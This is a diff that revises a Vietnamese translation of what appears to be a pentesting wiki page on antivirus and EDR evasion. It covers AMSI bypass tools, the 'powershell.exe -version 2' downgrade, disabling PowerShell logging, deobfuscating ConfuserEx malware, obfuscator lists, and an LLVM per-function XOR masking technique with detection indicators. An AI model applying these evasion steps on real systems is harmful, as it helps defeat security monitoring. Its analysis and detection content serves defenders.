+- Được thấy sử dụng trong các trình tải chạy qua LOLBins (ví dụ: `regsvr32` gọi `DllRegisterServer`).
 
-Công cụ **[https://github.com/Flangvik/AMSI.fail](https://github.com/Flangvik/AMSI.fail)** cũng tạo script để bypass AMSI.
-Công cụ **[https://amsibypass.com/](https://amsibypass.com/)** cũng tạo script để bypass AMSI và tránh signature bằng cách ngẫu nhiên hóa hàm do người dùng định nghĩa, biến, biểu thức ký tự, đồng thời áp dụng chữ hoa/thường ngẫu nhiên cho các từ khóa PowerShell để tránh signature.
+Công cụ **[https://github.com/Flangvik/AMSI.fail](https://github.com/Flangvik/AMSI.fail)** cũng tạo tập lệnh để vượt qua AMSI.
+Công cụ **[https://amsibypass.com/](https://amsibypass.com/)** cũng tạo tập lệnh để vượt qua AMSI bằng cách tránh chữ ký thông qua việc ngẫu nhiên hóa hàm do người dùng định nghĩa, biến và biểu thức ký tự, đồng thời áp dụng kiểu chữ hoa chữ thường ngẫu nhiên cho các từ khóa PowerShell để tránh bị nhận diện bằng chữ ký.
 
-**Xóa signature bị phát hiện**
+**Xóa chữ ký bị phát hiện**
 
-Bạn có thể dùng các công cụ như **[https://github.com/cobbr/PSAmsi](https://github.com/cobbr/PSAmsi)** và **[https://github.com/RythmStick/AMSITrigger](https://github.com/RythmStick/AMSITrigger)** để xóa signature AMSI bị phát hiện khỏi bộ nhớ của tiến trình hiện tại. Công cụ này hoạt động bằng cách quét bộ nhớ của tiến trình hiện tại để tìm signature AMSI, sau đó ghi đè bằng các lệnh NOP, qua đó xóa signature khỏi bộ nhớ.
+Bạn có thể dùng một công cụ như **[https://github.com/cobbr/PSAmsi](https://github.com/cobbr/PSAmsi)** và **[https://github.com/RythmStick/AMSITrigger](https://github.com/RythmStick/AMSITrigger)** để xóa chữ ký AMSI được phát hiện khỏi bộ nhớ của tiến trình hiện tại. Công cụ này quét bộ nhớ của tiến trình hiện tại để tìm chữ ký AMSI, sau đó ghi đè chữ ký đó bằng các lệnh NOP, qua đó xóa chữ ký khỏi bộ nhớ.
 
 **Các sản phẩm AV/EDR sử dụng AMSI**
 
-Bạn có thể tìm thấy danh sách các sản phẩm AV/EDR sử dụng AMSI tại **[https://github.com/subat0mik/whoamsi](https://github.com/subat0mik/whoamsi)**.
+Bạn có thể tìm danh sách các sản phẩm AV/EDR sử dụng AMSI tại **[https://github.com/subat0mik/whoamsi](https://github.com/subat0mik/whoamsi)**.
 
 **Sử dụng PowerShell phiên bản 2**
-Nếu sử dụng PowerShell phiên bản 2, AMSI sẽ không được tải, vì vậy bạn có thể chạy script mà không bị AMSI quét. Bạn có thể làm như sau:
+Nếu dùng PowerShell phiên bản 2, AMSI sẽ không được tải, vì vậy bạn có thể chạy tập lệnh mà không bị AMSI quét. Bạn có thể thực hiện như sau:
 
 ```bash
 powershell.exe -version 2
 ```
 
-## PS Logging
+## <span class="translation-source-anchor" id="ps-logging"></span>Ghi nhật ký PS
 
-PowerShell logging là tính năng cho phép ghi lại tất cả lệnh PowerShell được thực thi trên hệ thống. Tính năng này có thể hữu ích cho mục đích kiểm tra và khắc phục sự cố, nhưng cũng có thể là **vấn đề đối với attacker muốn né tránh bị phát hiện**.
+Ghi nhật ký PowerShell là tính năng cho phép ghi lại tất cả các lệnh PowerShell được thực thi trên hệ thống. Tính năng này có thể hữu ích cho mục đích kiểm tra và khắc phục sự cố, nhưng cũng có thể gây **khó khăn cho những kẻ tấn công muốn né tránh bị phát hiện**.
 
-Để bypass PowerShell logging, bạn có thể dùng các kỹ thuật sau:
+Để vượt qua tính năng ghi nhật ký PowerShell, bạn có thể sử dụng các kỹ thuật sau:
 
-- **Tắt PowerShell Transcription và Module Logging**: Bạn có thể dùng công cụ như [https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs](https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs) cho mục đích này.
-- **Dùng PowerShell version 2**: Nếu dùng PowerShell version 2, AMSI sẽ không được tải, vì vậy bạn có thể chạy script mà không bị AMSI quét. Bạn có thể thực hiện việc này bằng lệnh: `powershell.exe -version 2`
-- **Dùng phiên PowerShell unmanaged**: Dùng [UnmanagedPowerShell](https://github.com/leechristensen/UnmanagedPowerShell) để host PowerShell mà không khởi chạy `powershell.exe` (cách tiếp cận mà `powerpick` của Cobalt Strike sử dụng). Cách này né được các biện pháp kiểm soát gắn riêng với tiến trình `powershell.exe`, nhưng tự nó không vô hiệu hóa AMSI, Script Block Logging hay mọi biện pháp bảo vệ PowerShell khác; phạm vi bảo vệ phụ thuộc vào runtime và cách triển khai host.
+- **Tắt tính năng ghi bản chép lời và ghi nhật ký mô-đun của PowerShell**: Bạn có thể dùng công cụ như [https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs](https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs) cho mục đích này.
+- **Sử dụng PowerShell phiên bản 2**: Nếu dùng PowerShell phiên bản 2, AMSI sẽ không được tải, vì vậy bạn có thể chạy tập lệnh mà không bị AMSI quét. Bạn có thể thực hiện như sau: `powershell.exe -version 2`
+- **Sử dụng phiên PowerShell không được quản lý**: Dùng [UnmanagedPowerShell](https://github.com/leechristensen/UnmanagedPowerShell) để lưu trữ PowerShell mà không khởi chạy `powershell.exe` (cách tiếp cận được dùng bởi `powerpick` của Cobalt Strike). Cách này né tránh các biện pháp kiểm soát gắn riêng với tiến trình `powershell.exe`, nhưng bản thân nó không vô hiệu hóa AMSI, Script Block Logging hay mọi biện pháp bảo vệ PowerShell khác; phạm vi bảo vệ tùy thuộc vào môi trường chạy và cách triển khai máy chủ.
 
 
-## Obfuscation
+## <span class="translation-source-anchor" id="obfuscation"></span>Làm rối mã
 
 > [!TIP]
-> Một số kỹ thuật obfuscation dựa vào việc mã hóa dữ liệu, làm tăng entropy của binary và khiến AV, EDR dễ phát hiện hơn. Hãy thận trọng và có thể chỉ mã hóa những phần cụ thể trong code nhạy cảm hoặc cần được che giấu.
+> Một số kỹ thuật làm rối mã dựa vào việc mã hóa dữ liệu, làm tăng entropy của tệp nhị phân và khiến các hệ thống AV, EDR dễ phát hiện hơn. Hãy thận trọng; có thể chỉ mã hóa những phần cụ thể trong mã nhạy cảm hoặc cần được ẩn đi.
 
-### Giải obfuscation các binary .NET được bảo vệ bằng ConfuserEx
+### <span class="translation-source-anchor" id="deobfuscating-confuserex-protected-net-binaries"></span>Giải làm rối các tệp nhị phân .NET được ConfuserEx bảo vệ
 
-Khi phân tích malware sử dụng ConfuserEx 2 (hoặc các bản fork thương mại), thường sẽ gặp nhiều lớp bảo vệ ngăn cản decompiler và sandbox. Quy trình dưới đây có thể **khôi phục IL gần như nguyên bản một cách đáng tin cậy**, sau đó có thể decompile thành C# bằng các công cụ như dnSpy hoặc ILSpy.<sup>[[10]](#references)</sup>
+Khi phân tích phần mềm độc hại sử dụng ConfuserEx 2 (hoặc các nhánh thương mại), thường sẽ gặp nhiều lớp bảo vệ ngăn cản trình dịch ngược và môi trường hộp cát.  Quy trình dưới đây đáng tin cậy trong việc **khôi phục IL gần như nguyên bản** , sau đó có thể dịch ngược thành C# bằng các công cụ như dnSpy hoặc ILSpy.<sup>[[10]](#references)</sup>
 
-1.  Gỡ bỏ anti-tampering – ConfuserEx mã hóa mọi *method body* và giải mã chúng bên trong static constructor của *module* (`<Module>.cctor`). Công cụ này cũng sửa PE checksum, khiến binary bị crash nếu có bất kỳ thay đổi nào. Dùng **AntiTamperKiller** để xác định các bảng metadata đã mã hóa, khôi phục các khóa XOR và ghi lại một assembly sạch:
+1.  Gỡ bỏ cơ chế chống giả mạo – ConfuserEx mã hóa mọi *phần thân phương thức* rồi giải mã chúng bên trong hàm khởi tạo tĩnh của *mô-đun* (`<Module>.cctor`).  Cơ chế này cũng sửa tổng kiểm tra PE, khiến mọi thay đổi đều làm tệp nhị phân bị lỗi.  Dùng **AntiTamperKiller** để xác định các bảng siêu dữ liệu đã mã hóa, khôi phục các khóa XOR và ghi lại một assembly sạch:
    ```bash
    # https://github.com/wwh1004/AntiTamperKiller
    python AntiTamperKiller.py Confused.exe Confused.clean.exe
    ```
-   Output chứa 6 tham số anti-tamper (`key0-key3`, `nameHash`, `internKey`), có thể hữu ích khi xây dựng unpacker của riêng bạn.
+   Kết quả chứa 6 tham số chống giả mạo (`key0-key3`, `nameHash`, `internKey`), có thể hữu ích khi xây dựng trình giải đóng gói của riêng bạn.
 
-2.  Khôi phục symbol / control-flow – đưa file *sạch* vào **de4dot-cex** (một fork của de4dot có hỗ trợ ConfuserEx).
+2.  Khôi phục ký hiệu / luồng điều khiển – đưa tệp *sạch* vào **de4dot-cex** (một nhánh của de4dot có hỗ trợ ConfuserEx).
    ```bash
    de4dot-cex -p crx Confused.clean.exe -o Confused.de4dot.exe
    ```
    Cờ:
-     • `-p crx` – chọn profile ConfuserEx 2
-     • de4dot sẽ gỡ bỏ việc làm phẳng control-flow, khôi phục namespace, class và tên biến ban đầu, đồng thời giải mã các chuỗi hằng.
+     • `-p crx` – chọn cấu hình ConfuserEx 2
+     • de4dot sẽ hoàn tác việc làm phẳng luồng điều khiển, khôi phục không gian tên, lớp và tên biến ban đầu, đồng thời giải mã các chuỗi hằng.
 
-3.  Loại bỏ proxy-call – ConfuserEx thay thế các lời gọi phương thức trực tiếp bằng các wrapper nhẹ (còn gọi là *proxy call*) để tiếp tục gây khó khăn cho việc dịch ngược.  Hãy xóa chúng bằng **ProxyCall-Remover**:
+3.  Loại bỏ lời gọi proxy – ConfuserEx thay các lời gọi phương thức trực tiếp bằng những trình bao bọc nhẹ (còn gọi là *lời gọi proxy*) để tiếp tục cản trở việc dịch ngược. Xóa chúng bằng **ProxyCall-Remover**:
    ```bash
    ProxyCall-Remover.exe Confused.de4dot.exe Confused.fixed.exe
    ```
-   Sau bước này, bạn sẽ thấy các .NET API thông thường như `Convert.FromBase64String` hoặc `AES.Create()` thay vì các hàm wrapper khó hiểu (`Class8.smethod_10`, …).
+   Sau bước này, bạn sẽ thấy các API .NET thông thường như `Convert.FromBase64String` hoặc `AES.Create()` thay vì các hàm bao khó hiểu (`Class8.smethod_10`, …).
 
-4.  Dọn dẹp thủ công – chạy binary thu được trong dnSpy, tìm các blob Base64 lớn hoặc việc sử dụng `RijndaelManaged`/`TripleDESCryptoServiceProvider` để xác định *payload* thực. Malware thường lưu payload dưới dạng mảng byte được mã hóa TLV, khởi tạo bên trong `<Module>.byte_0`.
+4.  Dọn dẹp thủ công – chạy tệp nhị phân thu được trong dnSpy, tìm các khối Base64 lớn hoặc chỗ sử dụng `RijndaelManaged`/`TripleDESCryptoServiceProvider` để xác định payload *thực* . Thông thường, mã độc lưu payload dưới dạng mảng byte mã hóa TLV được khởi tạo bên trong `<Module>.byte_0`.
 
-Chuỗi bước trên khôi phục luồng thực thi **mà không cần** chạy sample độc hại – rất hữu ích khi làm việc trên workstation offline.
+Chuỗi thao tác trên khôi phục luồng thực thi **mà không** cần chạy mẫu độc hại – hữu ích khi làm việc trên máy trạm ngoại tuyến.
 
-> 🛈  ConfuserEx tạo một custom attribute có tên `ConfusedByAttribute`, có thể dùng làm IOC để tự động phân loại sample.
+> 🛈 ConfuserEx tạo một thuộc tính tùy chỉnh có tên `ConfusedByAttribute`, có thể dùng làm IOC để tự động phân loại sơ bộ các mẫu.
 
-#### Một dòng lệnh
+#### <span class="translation-source-anchor" id="one-liner"></span>Một dòng lệnh
 ```bash
 autotok.sh Confused.exe  # wrapper that performs the 3 steps above sequentially
 ```
 
 ---
 
-- [**InvisibilityCloak**](https://github.com/h4wkst3r/InvisibilityCloak)**: obfuscator C#**
-- [**Obfuscator-LLVM**](https://github.com/obfuscator-llvm/obfuscator): Mục tiêu của dự án này là cung cấp một fork mã nguồn mở của bộ biên dịch [LLVM](http://www.llvm.org/), có khả năng tăng cường bảo mật phần mềm thông qua [code obfuscation](<http://en.wikipedia.org/wiki/Obfuscation_(software)>) và chống giả mạo.
-- [**ADVobfuscator**](https://github.com/andrivet/ADVobfuscator): ADVobfuscator minh họa cách sử dụng ngôn ngữ `C++11/14` để tạo code obfuscated tại thời điểm biên dịch mà không cần công cụ bên ngoài và không sửa đổi compiler.
-- [**obfy**](https://github.com/fritzone/obfy): Thêm một lớp các thao tác obfuscated được tạo bằng framework C++ template metaprogramming, khiến việc crack ứng dụng trở nên khó khăn hơn đôi chút.
-- [**Alcatraz**](https://github.com/weak1337/Alcatraz)**:** Alcatraz là một obfuscator binary x64 có thể obfuscate nhiều loại tệp PE khác nhau, bao gồm: .exe, .dll, .sys
-- [**metame**](https://github.com/a0rtega/metame): Metame là một engine mã metamorphic đơn giản dành cho các executable bất kỳ.
-- [**ropfuscator**](https://github.com/ropfuscator/ropfuscator): ROPfuscator là framework obfuscation code chi tiết cho các ngôn ngữ được LLVM hỗ trợ, sử dụng ROP (return-oriented programming). ROPfuscator obfuscate chương trình ở cấp mã assembly bằng cách chuyển các instruction thông thường thành chuỗi ROP, phá vỡ cách hình dung thông thường của chúng ta về luồng điều khiển.
-- [**Nimcrypt**](https://github.com/icyguider/nimcrypt): Nimcrypt là một .NET PE Crypter được viết bằng Nim
+- [**InvisibilityCloak**](https://github.com/h4wkst3r/InvisibilityCloak)**: trình làm rối mã C#**
+- [**Obfuscator-LLVM**](https://github.com/obfuscator-llvm/obfuscator): Mục tiêu của dự án này là cung cấp một nhánh mã nguồn mở của bộ công cụ biên dịch [LLVM](http://www.llvm.org/), có khả năng tăng cường bảo mật phần mềm thông qua [làm rối mã](<http://en.wikipedia.org/wiki/Obfuscation_(software)>) và chống giả mạo.
+- [**ADVobfuscator**](https://github.com/andrivet/ADVobfuscator): ADVobfuscator minh họa cách sử dụng ngôn ngữ `C++11/14` để tạo mã đã làm rối ngay tại thời điểm biên dịch mà không cần công cụ bên ngoài và không phải sửa đổi trình biên dịch.
+- [**obfy**](https://github.com/fritzone/obfy): Thêm một lớp các phép toán đã làm rối, được tạo bởi framework siêu lập trình mẫu C++, giúp gây khó khăn hơn đôi chút cho người muốn bẻ khóa ứng dụng.
+- [**Alcatraz**](https://github.com/weak1337/Alcatraz)**:** Alcatraz là một công cụ làm rối mã nhị phân x64, có khả năng làm rối nhiều loại tệp PE khác nhau, bao gồm: .exe, .dll, .sys
+- [**metame**](https://github.com/a0rtega/metame): Metame là một engine mã biến hình đơn giản dành cho các tệp thực thi bất kỳ.
+- [**ropfuscator**](https://github.com/ropfuscator/ropfuscator): ROPfuscator là framework làm rối mã ở mức độ chi tiết cho các ngôn ngữ được LLVM hỗ trợ, sử dụng ROP (lập trình hướng về lệnh trả về). ROPfuscator làm rối chương trình ở cấp mã hợp ngữ bằng cách biến đổi các lệnh thông thường thành chuỗi ROP, phá vỡ cách hình dung tự nhiên của chúng ta về luồng điều khiển thông thường.
+- [**Nimcrypt**](https://github.com/icyguider/nimcrypt): Nimcrypt là một công cụ mã hóa PE .NET được viết bằng Nim
 - [**inceptor**](https://github.com/klezVirus/inceptor)**:** Inceptor có thể chuyển EXE/DLL hiện có thành shellcode rồi nạp chúng
 
-### Tự che giấu từng hàm với sự hỗ trợ của LLVM compiler
+### <span class="translation-source-anchor" id="llvm-compiler-assisted-per-function-self-masking"></span>Tự che giấu theo từng hàm, có hỗ trợ của trình biên dịch LLVM
 
-Thay vì chỉ che giấu toàn bộ implant khi nó đang ngủ, một backend LLVM X86 đã sửa đổi có thể giữ các hàm được chọn ở trạng thái XOR-masked bất cứ khi nào chúng không hoạt động. PoC Function Peekaboo chọn các tên đã được demangle có chứa `REG_`, chèn các stub đầu vào/đầu ra độc lập vị trí quanh mã máy cuối cùng, đồng thời xuất một masking handler dùng chung trong `.text`; chữ ký ở cấp mã nguồn và calling convention Windows x64 vẫn không thay đổi.<sup>[[38]](#references)[[39]](#references)</sup>
+Thay vì chỉ che giấu toàn bộ implant khi nó ở trạng thái ngủ, một backend LLVM X86 đã sửa đổi có thể giữ các hàm được chọn ở trạng thái che XOR bất cứ khi nào chúng không hoạt động. PoC Function Peekaboo chọn các tên đã được gỡ rối chứa `REG_`, chèn các stub vào/ra độc lập với vị trí quanh mã máy cuối cùng, đồng thời tạo một trình xử lý che giấu dùng chung trong `.text`; chữ ký ở cấp mã nguồn và quy ước gọi hàm Windows x64 vẫn không thay đổi.<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Chuyển đổi luồng điều khiển của backend
+#### <span class="translation-source-anchor" id="backend-control-flow-transformation"></span>Biến đổi luồng điều khiển ở backend
 
-Thao tác này cần được thực hiện sau instruction selection và optimization vì phép biến đổi phải bao quát **mọi lệnh return được phát sinh** và xác định chính xác bố cục x86. Một `MachineFunctionPass` chạy trước bước phát sinh mã sẽ tìm `MachineInstr::isReturn()` cuối cùng, xóa nó để đường đi cuối cùng rơi vào epilogue được nối thêm, đồng thời thay các lệnh return trước đó bằng `JMP_1 handler`. Giữ lại mọi thao tác tháo stack/frame do compiler tạo ra trước mỗi lệnh return; chỉ chuyển hướng chính lệnh return đó.<sup>[[38]](#references)[[39]](#references)</sup>
+Thao tác này nên được thực hiện sau bước chọn lệnh và tối ưu hóa, vì phép biến đổi phải bao quát **mọi lệnh trả về được phát ra** và biết chính xác bố cục x86. Một `MachineFunctionPass` chạy trước khi phát mã tìm `MachineInstr::isReturn()` cuối cùng, xóa nó để đường đi cuối cùng rơi tiếp vào phần kết thúc được nối thêm, rồi thay các lệnh trả về trước đó bằng `JMP_1 handler`. Giữ nguyên mọi thao tác tháo dỡ ngăn xếp/frame do trình biên dịch tạo ra trước mỗi lệnh trả về; chỉ chuyển hướng chính lệnh trả về đó.<sup>[[38]](#references)[[39]](#references)</sup>
 
-`X86AsmPrinter::emitFunctionBodyStart()` và `X86AsmPrinter::emitFunctionBodyEnd()` phát sinh các stub cho từng hàm, còn `emitEndOfAsmFile()` phát sinh handler. Các symbol được dùng chung giữa các giai đoạn phát sinh cho phép một nhánh prologue trỏ đến epilogue được phát sinh sau đó; với một lệnh `je` gần được phát sinh thủ công, hãy ghi `0F 84` theo sau bởi biểu thức MC bốn byte `target - address_after_je`. Thay vào đó, có thể phát sinh các lệnh gọi và nhảy đến handler dưới dạng đối tượng `MCInst` (`CALL64pcrel32` và `JMP_1`). Khi không chọn hàm nào và không thay đổi gì, pass phải trả về `false`; PoC trả về `true` không chính xác trong trường hợp đó.<sup>[[38]](#references)[[39]](#references)</sup>
+`X86AsmPrinter::emitFunctionBodyStart()` và `emitFunctionBodyEnd()` phát ra các đoạn mã phụ trợ cho từng hàm, còn `emitEndOfAsmFile()` phát ra trình xử lý. Các ký hiệu dùng chung giữa các giai đoạn phát mã cho phép nhánh ở phần mở đầu hướng đến phần kết thúc được phát ra sau đó; với một lệnh `je` gần được phát thủ công, hãy ghi `0F 84`, theo sau là biểu thức MC bốn byte `target - address_after_je`. Thay vào đó, có thể phát các lệnh gọi và nhảy đến trình xử lý dưới dạng đối tượng `MCInst` (`CALL64pcrel32` và `JMP_1`). Nếu không được chọn và không thay đổi gì, pass phải trả về `false`; PoC trả về `true` sai ở nhánh đó.<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Metadata và khởi tạo trước CRT
+#### <span class="translation-source-anchor" id="metadata-and-pre-crt-initialization"></span>Siêu dữ liệu và khởi tạo trước CRT
 
-PoC đặt một khóa XOR cùng các bản ghi 16 byte chứa con trỏ hàm được loader relocation và độ dài runtime trong `.funcmeta`. Mặc dù trường C là `uint32_t`, handler truy cập một QWORD tại offset `+8` của bản ghi, đọc cả độ dài lẫn phần padding, rồi tăng con trỏ bản ghi thêm `0x10`. Tên section PE chỉ có thể dài tối đa tám byte, vì vậy tra cứu runtime thấy `.funcmet`. Một patcher bên ngoài thêm `.stub` có quyền thực thi, lưu RVA entry point cũ trong stub và chuyển hướng `AddressOfEntryPoint`; PIC stub lấy image base từ `gs:[0x60]` → `[PEB+0x10]`, duyệt các import PE32+ để phân giải một `VirtualProtect` đã được import, rồi chạy trước CRT.<sup>[[38]](#references)[[39]](#references)</sup>
+PoC đặt một khóa XOR và các bản ghi 16 byte chứa con trỏ hàm được trình nạp xử lý tái định vị cùng độ dài lúc chạy trong `.funcmeta`. Mặc dù trường C có kiểu `uint32_t`, trình xử lý truy cập một QWORD tại độ lệch `+8` của bản ghi, lấy cả độ dài lẫn phần đệm, rồi tăng vị trí bản ghi thêm `0x10`. Tên section PE chỉ chiếm tám byte, vì vậy thao tác tra cứu lúc chạy sẽ thấy `.funcmet`. Một chương trình vá bên ngoài thêm một `.stub` có quyền thực thi, lưu RVA của điểm vào cũ trong stub và chuyển hướng `AddressOfEntryPoint`; stub PIC lấy địa chỉ cơ sở của ảnh từ `gs:[0x60]` → `[PEB+0x10]`, duyệt các mục nhập PE32+ để phân giải `VirtualProtect` đã được nhập sẵn, rồi chạy trước CRT.<sup>[[38]](#references)[[39]](#references)</sup>
 
-Quá trình khởi tạo đặt một giá trị sentinel trong `gs:[0xE8]` rồi gọi từng hàm trong metadata. Prologue luôn ở dạng có thể đọc được sẽ ghi địa chỉ bắt đầu của hàm vào `gs:[0xF0]`, phát hiện sentinel và bỏ qua phần thân vẫn chưa được mã hóa. Sau đó, epilogue dùng `call handler`; khi handler lưu 13 register (`0x68` byte), địa chỉ trả về tại `[rsp+0x68]` chính là điểm cuối của hàm đã được biến đổi, vì vậy có thể ghi `end - start` vào bản ghi metadata của hàm. Stub xóa sentinel rồi nhảy đến `ImageBase + original_entry_point_RVA` sau khi tất cả phần thân đã được mã hóa.<sup>[[38]](#references)[[39]](#references)</sup>
+Quá trình khởi tạo đặt một giá trị sentinel tại `gs:[0xE8]` và gọi mọi hàm trong siêu dữ liệu. Phần mở đầu luôn đọc được ghi lại điểm bắt đầu của hàm tại `gs:[0xF0]`, phát hiện giá trị sentinel và bỏ qua phần thân vẫn chưa được mã hóa. Sau đó, phần kết thúc dùng `call handler`; khi trình xử lý lưu 13 thanh ghi (dài `0x68` byte), địa chỉ trả về tại `[rsp+0x68]` chính là điểm kết thúc của hàm đã biến đổi, nên có thể ghi `end - start` vào bản ghi siêu dữ liệu tương ứng. Sau khi mọi phần thân đã được làm mờ, stub xóa giá trị sentinel rồi nhảy đến `ImageBase + original_entry_point_RVA`.<sup>[[38]](#references)[[39]](#references)</sup>
 
-Trong một lần gọi thông thường, prologue gọi cùng handler đối xứng để giải mã phần thân. Đường đi cuối cùng rơi vào epilogue được nối thêm, còn mọi lệnh return trước đó đều nhảy thẳng đến handler dùng chung. Epilogue thông thường cũng dùng `jmp handler` thay vì `call`, vì vậy sau khi mã hóa lại, lệnh `ret` của handler lấy địa chỉ trả về ban đầu của caller và giữ nguyên giá trị trả về của hàm trong `RAX`.<sup>[[38]](#references)[[39]](#references)</sup>
+Trong một lần gọi bình thường, phần mở đầu gọi cùng trình xử lý đối xứng để giải mã phần thân. Luồng cuối cùng đi vào phần kết thúc được nối thêm, còn mọi lệnh trả về trước đó đều nhảy thẳng đến trình xử lý dùng chung. Phần kết thúc thông thường cũng dùng `jmp handler` thay vì `call`, vì vậy sau khi mã hóa lại, lệnh `ret` của trình xử lý lấy địa chỉ trả về của bên gọi ban đầu và giữ nguyên giá trị trả về của hàm trong `RAX`.<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Primitive che giấu và dấu hiệu phân tích
+#### <span class="translation-source-anchor" id="masking-primitive-and-analysis-indicators"></span>Nguyên hàm làm mờ và các dấu hiệu phân tích
 
-Handler tìm bản ghi hiện tại, bỏ qua prologue cố định có thể nhìn thấy (`0x46` byte trong bản build này), đổi phần còn lại thành `PAGE_EXECUTE_READWRITE`, XOR từng byte bằng byte thấp của khóa, rồi đặt lại thành `PAGE_EXECUTE_READ`. Do đó, cùng một vòng lặp sẽ giải mã khi vào hàm và mã hóa khi mỗi lần thoát bình thường.<sup>[[38]](#references)[[39]](#references)</sup>
+Trình xử lý tìm bản ghi hiện tại, bỏ qua phần mở đầu cố định có thể nhìn thấy (`0x46` byte trong bản dựng này), đổi quyền của phần còn lại thành `PAGE_EXECUTE_READWRITE`, XOR từng byte với byte thấp của khóa, rồi đặt quyền thành `PAGE_EXECUTE_READ`. Do đó, cùng một vòng lặp giải mã khi vào và mã hóa khi mỗi lần thoát bình thường.<sup>[[38]](#references)[[39]](#references)</sup>
 
 Các dấu hiệu có độ tin cậy cao của thiết kế này gồm:<sup>[[38]](#references)[[39]](#references)</sup>
 
-- entry point nằm trong `.stub` có quyền thực thi và section `.funcmet` chứa khóa cùng các con trỏ `.text` đã relocation;
-- thao tác phân tích PEB, import table và section table trước CRT, sau đó gọi qua từng con trỏ metadata;
-- các prologue PIC `call`/`pop` giống hệt nhau và nhiều điểm return được chuyển hướng đến một handler;
-- các thao tác ghi vào `gs:[0xE8]`, `gs:[0xF0]` và `gs:[0xF8]`, tiếp theo là nhiều lần chuyển trạng thái `VirtualProtect` và ghi XOR từng byte vào các trang executable được ánh xạ từ image.
+- điểm vào nằm trong một `.stub` có quyền thực thi và section `.funcmet` chứa khóa cùng các con trỏ `.text` đã được tái định vị;
+- phân tích PEB, bảng nhập và bảng section trước CRT, sau đó gọi thông qua từng con trỏ siêu dữ liệu;
+- các tiền tố PIC `call`/`pop` giống hệt nhau và nhiều vị trí trả về được chuyển hướng đến một trình xử lý duy nhất;
+- ghi vào `gs:[0xE8]`, `gs:[0xF0]` và `gs:[0xF8]`, tiếp theo là các lần chuyển đổi `VirtualProtect` lặp lại và các thao tác XOR từng byte vào những trang thực thi được ánh xạ từ ảnh.
 
-Đây là kỹ thuật né memory scanner, không phải bảo vệ bằng mật mã: tệp đã patch vẫn chứa phần thân gốc ở dạng rõ, và debugger có thể đặt breakpoint tại `VirtualProtect` hoặc vòng lặp XOR rồi dump hàm đang hoạt động. XOR một byte, metadata có thể đọc được và ranh giới cố định `0x46` cũng khiến việc khôi phục offline trở nên đơn giản.<sup>[[38]](#references)[[39]](#references)</sup>
+Đây là cách né tránh trình quét bộ nhớ, không phải biện pháp bảo vệ mật mã: tệp đã vá vẫn chứa phần thân nguyên bản ở dạng rõ, và trình gỡ lỗi có thể đặt điểm dừng tại `VirtualProtect` hoặc vòng lặp XOR rồi trích xuất hàm đang hoạt động. XOR một byte, siêu dữ liệu có thể đọc được và ranh giới `0x46` cố định cũng khiến việc khôi phục ngoại tuyến trở nên đơn giản.<sup>[[38]](#references)[[39]](#references)</sup>
 
 > [!WARNING]
-> Các slot TEB trong PoC là thread-local, nhưng các code page đã sửa đổi có phạm vi toàn process. Vì vậy, việc vào hàm đồng thời hoặc đệ quy có thể bật/tắt lại các instruction trong khi một lần gọi khác đang thực thi; exception và các lối thoát không cục bộ cũng có thể bỏ qua bước mã hóa lại. Một implementation vững chắc phải đồng bộ hóa các lần chuyển trạng thái, khôi phục đúng protection được trả về qua `lpflOldProtect`, tránh hard-code độ dài stub, kiểm tra cả đường đi `call` lẫn `jmp` để bảo đảm căn chỉnh stack x64, và gọi `FlushInstructionCache` sau khi ghi lại byte executable. Microsoft nêu rõ caller chịu trách nhiệm đảm bảo tính nhất quán của instruction cache khi sửa đổi mã executable.<sup>[[38]](#references)[[39]](#references)[[40]](#references)</sup>
+> Các vị trí TEB trong PoC là cục bộ theo luồng, nhưng các trang mã đã sửa đổi có phạm vi toàn tiến trình. Do đó, việc vào hàm đồng thời hoặc đệ quy có thể khiến các lệnh bị đảo trạng thái trong khi một lần gọi khác đang thực thi; ngoại lệ và các lần thoát không cục bộ cũng có thể bỏ qua bước mã hóa lại. Một triển khai vững chắc phải đồng bộ hóa các lần chuyển đổi, khôi phục đúng quyền bảo vệ được trả về qua `lpflOldProtect`, tránh độ dài stub được mã hóa cứng, kiểm tra cả các đường đi `call` lẫn `jmp` về căn chỉnh ngăn xếp x64, đồng thời gọi `FlushInstructionCache` sau khi ghi lại các byte thực thi. Microsoft nêu rõ rằng bên gọi chịu trách nhiệm đảm bảo tính nhất quán của bộ nhớ đệm lệnh khi mã thực thi bị sửa đổi.<sup>[[38]](#references)[[39]](#references)[[40]](#references)</sup>
 
-## SmartScreen & MoTW
+## <span class="translation-source-anchor" id="smartscreen--motw"></span>SmartScreen và MoTW
 
-Có thể bạn đã thấy màn hình này khi tải một số executable từ internet và chạy chúng.
+Có thể bạn đã thấy màn hình này khi tải xuống và chạy một số tệp thực thi từ internet.
 
 Microsoft Defender SmartScreen là một cơ chế bảo mật nhằm bảo vệ người dùng cuối khỏi việc chạy các ứng dụng có khả năng độc hại.
 
 <figure><img src="../images/image (664).png" alt=""><figcaption></figcaption></figure>
 
-SmartScreen chủ yếu hoạt động dựa trên danh tiếng; điều đó có nghĩa là các ứng dụng ít được tải xuống sẽ kích hoạt SmartScreen, cảnh báo và ngăn người dùng cuối chạy tệp (mặc dù vẫn có thể chạy tệp bằng cách nhấp vào Xem thêm -> Vẫn chạy).
+SmartScreen chủ yếu hoạt động dựa trên danh tiếng, nghĩa là những ứng dụng ít được tải xuống sẽ kích hoạt SmartScreen, qua đó cảnh báo và ngăn người dùng cuối chạy tệp (mặc dù vẫn có thể chạy tệp bằng cách nhấp vào Thông tin khác -> Vẫn chạy).
 
-**MoTW** (Mark of The Web) là một [NTFS Alternate Data Stream](<https://en.wikipedia.org/wiki/NTFS#Alternate_data_stream_(ADS)>) có tên Zone.Identifier, được tự động tạo khi tải tệp từ internet, kèm theo URL nơi tệp được tải xuống.
+**MoTW** (Mark of The Web) là một [luồng dữ liệu thay thế NTFS](<https://en.wikipedia.org/wiki/NTFS#Alternate_data_stream_(ADS)>) có tên Zone.Identifier, được tự động tạo khi tải tệp xuống từ internet cùng với URL nơi tải tệp xuống.
 
-<figure><img src="../images/image (237).png" alt=""><figcaption><p>Kiểm tra ADS Zone.Identifier của một tệp được tải xuống từ internet.</p></figcaption></figure>
